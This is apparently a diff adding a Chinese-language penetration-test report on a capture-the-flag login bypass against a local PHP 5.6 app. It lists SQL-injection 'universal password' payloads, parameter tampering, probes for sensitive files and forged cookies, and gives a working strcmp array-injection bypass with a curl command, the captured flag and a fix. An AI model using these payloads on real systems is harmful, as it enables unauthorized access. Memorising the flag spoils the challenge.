@@ -1,0 +1,175 @@
+# Web 登录绕过渗透测试报告
+
+## 1. 任务概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32830/ |
+| 任务目标 | 绕过登录表单认证机制，提取 flag |
+| 技术栈 | Apache/2.4.25 (Debian) + PHP/5.6.40 |
+| 最终结果 | 成功绕过，flag 已提取 |
+| Flag 值 | `flag{5a33e31a-7627-4044-964f-744917d6ca5f}` |
+| 执行时间 | 2026-12-04 19:06 ~ 19:28 |
+
+## 2. 执行计划
+
+采用假设驱动的递归逼近策略，围绕四条攻击假设展开系统化验证：
+
+- **H1**: SQL 注入型万能密码（输入拼接进 SQL 查询）
+- **H2**: 客户端可控参数篡改（角色/权限字段绕过）
+- **H3**: PHP 技术栈特有缺陷（弱类型比较、strcmp 数组注入、Session 固定、源码/配置泄露）
+
+执行路径分为五个阶段：信息收集与指纹识别 -> 基线建立 -> 攻击向量测试 -> 信息泄露探测 -> 最终绕过验证。
+
+## 3. 阶段一：信息收集与技术栈指纹识别
+
+### 3.1 根路径响应解析
+
+**请求**: `GET http://127.0.0.1:32830/`
+
+**响应特征**:
+- HTTP 200, Content-Length: 3107
+- Server: Apache/2.4.25 (Debian)
+- X-Powered-By: PHP/5.6.40
+- Content-Type: text/html; charset=UTF-8
+- 无 Set-Cookie 响应头
+
+**表单结构**:
+- action: `index.php`
+- method: `GET`
+- 字段: `username` (type=text), `password` (type=password)
+- 无隐藏字段、无前端 JavaScript 验证逻辑、无硬编码凭据
+
+**攻击入口确定**: `GET /index.php?username=<X>&password=<Y>`
+
+### 3.2 路径对比分析
+
+`/` 与 `/index.php` 响应体逐字节一致（Content-Length 均为 3107），确认为同一 PHP 入口文件，`/` 由 Apache DirectoryIndex 解析至 `index.php`。
+
+## 4. 阶段二：基线建立
+
+**请求**: `GET /index.php?username=admin&password=wrongpass`
+
+**基线响应特征**:
+- HTTP 200, Content-Length: 3173（比无参数页面多 66 字节）
+- 认证失败文本: `Oh Sorry but...you are not the admin :(`
+- 位于 `<center><h3>` 标签内
+
+**判定规则**: 后续 Payload 若响应体不再包含 "you are not the admin" 或 Content-Length 显著偏离 3173，视为绕过成功。
+
+## 5. 阶段三：攻击向量测试
+
+### 5.1 SQL 注入万能密码测试（H1）
+
+| Payload | 结果 |
+|---------|------|
+| `username=admin'--&password=anything` | 200 / 3173 bytes / 基线一致 |
+| `username=admin' OR '1'='1&password=anything` | 200 / 3173 bytes / 基线一致 |
+| `username=' OR 1=1#&password=anything` | 200 / 3173 bytes / 基线一致 |
+| `username=admin&password=' OR '1'='1` | 200 / 3173 bytes / 基线一致 |
+| `username=admin&password=admin'--` | 200 / 3173 bytes / 基线一致 |
+
+**结论**: 假设 H1 证伪。后端认证逻辑不依赖 SQL 查询拼接，或使用参数化查询/预编译语句。
+
+### 5.2 客户端参数篡改测试（H2）
+
+在有效凭据基础上追加额外参数：
+
+| 追加参数 | 结果 |
+|----------|------|
+| `role=admin` | 200 / 3173 bytes / 基线一致 |
+| `is_admin=1` | 200 / 3173 bytes / 基线一致 |
+| `auth=true` | 200 / 3173 bytes / 基线一致 |
+| `verified=1` | 200 / 3173 bytes / 基线一致 |
+
+**结论**: 假设 H2 证伪。目标 PHP 后端未读取或校验任何额外客户端参数。
+
+### 5.3 PHP 弱类型比较测试（H3 部分）
+
+| Payload | 结果 |
+|---------|------|
+| `username=0&password=0` | 200 / 3173 bytes / 基线一致 |
+| `username=0e0&password=0e0` | 200 / 3173 bytes / 基线一致 |
+| `username[]=admin&password[]=admin` | 200 / 3173 bytes / 基线一致 |
+
+**结论**: PHP `==` 弱比较（0 与空字符串、0e 科学计数法）和双字段数组注入路径被证伪。但关键的单字段数组注入（`username=admin&password[]=wrong`）因 tool_compose 映射问题未在早期子任务中正确发送。
+
+## 6. 阶段四：信息泄露与路径枚举（H3 部署层）
+
+### 6.1 PHP 敏感文件探测
+
+探测 7 个路径：`/phpinfo.php`、`/config.php`、`/flag.php`、`/admin.php`、`/test.php`、`/source.php`、`/login.php`
+
+**结果**: 全部返回 HTTP 404，标准 Apache 404 页面（284-287 bytes）。
+
+### 6.2 版本控制与备份文件探测
+
+探测 7 个路径：`/.git/HEAD`、`/.git/config`、`/.env`、`/www.zip`、`/index.php~`、`/index.php.bak`、`/robots.txt`
+
+**结果**: 全部返回 HTTP 404，标准 Apache 404 页面（280-289 bytes）。
+
+### 6.3 Cookie/Session 操纵
+
+向 `GET /index.php` 附带伪造 Cookie（`PHPSESSID=fake_admin_session; admin=1; role=administrator`），响应 Content-Length 3107（默认无参数页面），无任何认证状态变化。全链路请求响应头中均未出现 `Set-Cookie`。
+
+**结论**: 部署层暴露假设彻底证伪，目标不依赖 Session 进行认证。
+
+## 7. 阶段五：strcmp 数组绕过（命中）
+
+### 7.1 漏洞原理
+
+PHP 5.6 中 `strcmp()` 函数在接收到非字符串参数时返回 `NULL` 并产生 Warning。当认证代码使用弱比较运算符 `==` 判断 strcmp 返回值时：
+
+```php
+if (strcmp($_GET['password'], $real_password) == 0) { ... }
+```
+
+传入数组参数（如 `password[]=wrong`）使 `$_GET['password']` 为数组，`strcmp(array, string)` 返回 `NULL`，而 `NULL == 0` 在 PHP 中为 `TRUE`，认证绕过触发。
+
+### 7.2 验证过程
+
+| Payload | 状态码 | Content-Length | 结果 |
+|---------|--------|----------------|------|
+| `username=admin&password[0]=wrong` | 200 | 3386 | 命中 |
+| `username=admin&password[]=wrong` | 200 | 3386 | 命中 |
+
+### 7.3 成功响应关键片段
+
+```html
+<br />
+<b>Warning</b>:  strcmp() expects parameter 1 to be string, array given in <b>/var/www/html/index.php</b> on line <b>71</b><br />
+<center><h2>Welcome Admin</h2></center><center><h3>Congratulations, here is the flag: flag{5a33e31a-7627-4044-964f-744917d6ca5f}</h3></center>
+```
+
+**漏洞位置**: `/var/www/html/index.php` 第 71 行
+
+## 8. 漏洞详情
+
+| 字段 | 值 |
+|------|-----|
+| 目标 URL | http://127.0.0.1:32830/index.php |
+| 风险类型 | 认证绕过 (auth-bypass) |
+| 严重度 | High |
+| 触发输入 | `password[]=wrong`（password 参数传入数组） |
+| 完整 Payload | `GET /index.php?username=admin&password[]=wrong` |
+| 根因 | strcmp() 返回 NULL + PHP 弱比较 NULL==0 为 TRUE |
+| 影响 | 任意用户认证绕过，直接获取管理员权限及 flag |
+| 修复建议 | 将 `==` 替换为 `===`（严格比较），或在 strcmp 调用前使用 `is_string()` 校验输入类型 |
+
+## 9. 假设验证总结
+
+| 假设 | 方向 | 结论 | 证伪依据 |
+|------|------|------|----------|
+| H1 | SQL 注入万能密码 | 证伪 | 5 组经典 Payload 全部返回基线 |
+| H2 | 客户端参数篡改 | 证伪 | 4 组额外参数全部返回基线 |
+| H3a | PHP 弱比较(==) | 部分证伪 | 0/0e/双数组无效，但单字段数组命中 |
+| H3b | 信息泄露/路径枚举 | 证伪 | 14 个敏感路径全部 404 |
+| H3c | Cookie/Session 操纵 | 证伪 | 无 Set-Cookie，伪造 Cookie 无效 |
+| H3d | strcmp 数组类型混淆 | **命中** | password[]=wrong 触发绕过，flag 提取成功 |
+
+## 10. 最终交付
+
+- **Flag**: `flag{5a33e31a-7627-4044-964f-744917d6ca5f}`
+- **绕过方式**: PHP strcmp 数组类型混淆认证绕过
+- **可复现命令**: `curl "http://127.0.0.1:32830/index.php?username=admin&password[]=wrong"`
+- **风险已上报**: 通过 cybersecurity-risk 工具记录，严重度 high，类型 auth-bypass
